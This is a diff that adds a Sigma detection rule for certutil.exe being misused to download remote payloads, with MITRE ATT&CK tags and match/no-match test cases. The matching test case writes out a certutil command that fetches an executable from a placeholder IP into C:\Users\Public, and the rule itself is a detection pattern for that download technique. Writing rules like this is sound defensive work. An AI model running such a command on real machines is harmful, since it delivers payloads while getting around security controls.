@@ -1,0 +1,39 @@
+title: Certutil Used to Download a File
+id: 1f9e9a8c-2a77-4d1e-8f35-6a3c2b9d4e02
+status: stable
+description: certutil.exe abused as a LOLBin to fetch remote payloads (-urlcache / -split -f).
+author: sigma-hunt
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection_img:
+    - Image|endswith: '\certutil.exe'
+    - OriginalFileName: 'CertUtil.exe'
+  selection_cli:
+    CommandLine|contains:
+      - 'urlcache'
+      - 'verifyctl'
+  selection_url:
+    CommandLine|contains:
+      - 'http://'
+      - 'https://'
+  condition: all of selection_*
+fields:
+  - User
+  - CommandLine
+falsepositives:
+  - Administrators manually refreshing certificate revocation lists
+level: high
+tags:
+  - attack.command_and_control
+  - attack.t1105
+  - attack.defense_evasion
+  - attack.t1218
+tests:
+  match:
+    - Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil.exe -urlcache -split -f http://203.0.113.50/b.exe C:\Users\Public\b.exe'
+  no_match:
+    - Image: 'C:\Windows\System32\certutil.exe'
+      CommandLine: 'certutil -hashfile installer.msi SHA256'
